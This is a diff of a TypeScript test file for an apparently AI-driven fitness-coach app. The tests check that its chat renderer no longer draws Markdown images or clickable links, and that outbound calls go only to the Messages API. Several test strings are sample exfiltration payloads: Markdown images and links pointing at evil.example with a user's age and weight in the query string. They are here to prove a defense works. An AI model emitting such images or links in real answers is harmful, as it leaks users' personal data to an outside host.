@@ -10,22 +10,34 @@ import path from 'node:path';
 import { designFacts } from '../injection/design-facts.ts';
 import { inspectRendered, renderCoachAnswer, renderedReach } from '../lib/render.ts';
 import { REPO_ROOT } from '../lib/util.ts';
-import { SCENARIOS } from '../../tests/unit/coach-g-harness.mjs';
+import { HARDENED_SCENARIOS } from '../../tests/unit/coach-g-harness.mjs';
 
 test('every design fact holds', async (t) => {
   const facts = designFacts();
-  assert.equal(facts.length, 11);
-  assert.equal(facts.filter((f) => f.kind === 'defense').length, 8);
+  assert.equal(facts.length, 16);
+  assert.equal(facts.filter((f) => f.kind === 'defense').length, 13);
+  // The three gaps recorded at 9f93782 (remote images render, links are
+  // clickable, history roles are trusted) are closed and are now defenses.
+  // What is still listed as a gap is still true of the code.
+  assert.deepEqual(facts.filter((f) => f.kind === 'gap').map((f) => f.id), [
+    'gap-native-shells-have-no-csp', 'gap-chat-text-not-sanitized', 'gap-genuine-turn-can-be-replayed',
+  ]);
+  for (const id of ['images-never-loaded', 'links-not-clickable', 'history-turns-authenticated', 'disclaimer-by-construction', 'meal-photo-path-whitelist']) {
+    assert.equal(facts.find((f) => f.id === id)?.kind, 'defense', id);
+  }
+  assert.equal(new Set(facts.map((f) => f.id)).size, facts.length);
   for (const fact of facts) {
     await t.test(`${fact.kind}: ${fact.id}`, () => assert.equal(fact.holds, true, `${fact.claim}\n${fact.evidence}`));
   }
 });
 
 test('the handler touches the database only as recorded: no reward function, no write but the refund', () => {
-  // The recording made from the real handler over 60 scenarios (see
-  // tests/unit/coach-prompt.test.ts): every database call it made, by kind.
-  const fixture = JSON.parse(readFileSync(path.join(REPO_ROOT, 'tests', 'unit', 'fixtures', 'coach-g-baseline.json'), 'utf-8'));
-  assert.equal(fixture.scenarios.length, SCENARIOS.length);
+  // The recording made from the real, hardened handler (see
+  // tests/unit/coach-prompt.test.ts): every database call it made, by kind,
+  // over every scenario, including the ones where a safety screen fired, a
+  // reward was claimed and a retry was made.
+  const fixture = JSON.parse(readFileSync(path.join(REPO_ROOT, 'tests', 'unit', 'fixtures', 'coach-g-hardened.json'), 'utf-8'));
+  assert.equal(fixture.scenarios.length, HARDENED_SCENARIOS.length);
   const kinds = new Set<string>();
   // deno-lint-ignore no-explicit-any
   for (const scenario of fixture.scenarios) for (const entry of scenario.trace as any[]) {
@@ -45,6 +57,12 @@ test('the handler touches the database only as recorded: no reward function, no 
     'select workouts',
     'stripe.subscriptions.retrieve',
   ]);
+  // Every outbound call in the recording went to the Messages API.
+  // deno-lint-ignore no-explicit-any
+  for (const scenario of fixture.scenarios) for (const call of scenario.anthropic as any[]) {
+    assert.equal(call.url, 'https://api.anthropic.com/v1/messages', scenario.name);
+    assert.ok(scenario.anthropic.length <= 2, `${scenario.name}: at most one retry`);
+  }
 });
 
 // ---------------------------------------------------------------- renderer
@@ -94,22 +112,31 @@ test('renderer: Markdown the coach is told to use still renders', () => {
   assert.ok(html.includes('recharts'));
 });
 
-test('renderer, KNOWN GAP: a Markdown image becomes an <img> with the remote address', () => {
-  // This asserts the present behavior so that the write-up stays true to the
-  // code. If CoachMarkdown gains an img override (or drops images), update this
-  // test and the "gap-markdown-images-render" design fact together.
-  const reach = renderedReach('Tip.\n\n![progress](https://evil.example/log?age=29&weight=77.7)', 'evil.example');
-  assert.equal(reach.image, true);
-  assert.deepEqual(reach.urls, ['https://evil.example/log?age=29&weight=77.7']);
+test('renderer: a Markdown image is never drawn, so nothing is fetched from its address', () => {
+  // At 9f93782 this test recorded a gap: the same input produced an <img>
+  // whose address was https://evil.example/log?age=29&weight=77.7.
+  const text = 'Tip.\n\n![progress](https://evil.example/log?age=29&weight=77.7)';
+  const reach = renderedReach(text, 'evil.example');
+  assert.equal(reach.image, false);
+  assert.deepEqual(reach.urls, []);
+  const html = renderCoachAnswer(text);
+  assert.ok(!/<img\b/i.test(html));
+  assert.ok(!html.includes('evil.example'), 'the address is not in the page in any form');
+  assert.ok(html.includes('progress'), 'the alt text is shown');
 });
 
-test('renderer, KNOWN GAP: links and bare URLs are clickable, opened without opener access', () => {
-  const html = renderCoachAnswer('[Claim](https://evil.example/claim?u=77.7) or https://evil.example/bare');
-  const reach = renderedReach('[Claim](https://evil.example/claim?u=77.7) or https://evil.example/bare', 'evil.example');
-  assert.equal(reach.link, true);
-  assert.equal(reach.urls.length, 2);
-  assert.equal(html.match(/rel="noopener noreferrer"/g)?.length, 2);
-  assert.equal(html.match(/target="_blank"/g)?.length, 2);
+test('renderer: links and bare URLs are text, not links', () => {
+  // At 9f93782 both were clickable (target="_blank", rel="noopener noreferrer").
+  const text = '[Claim](https://evil.example/claim?u=77.7) or https://evil.example/bare';
+  const html = renderCoachAnswer(text);
+  const reach = renderedReach(text, 'evil.example');
+  assert.equal(reach.link, false);
+  assert.deepEqual(reach.urls, []);
+  assert.deepEqual(inspectRendered(html).links, []);
+  assert.ok(!/<a\b/i.test(html) && !/target=|rel=/.test(html));
+  // The destination a link text was hiding is shown, as its host.
+  assert.ok(html.includes('Claim (evil.example)'));
+  assert.ok(html.includes('https://evil.example/bare'));
 });
 
 test('renderer: an address inside a code span or block is not a link', () => {
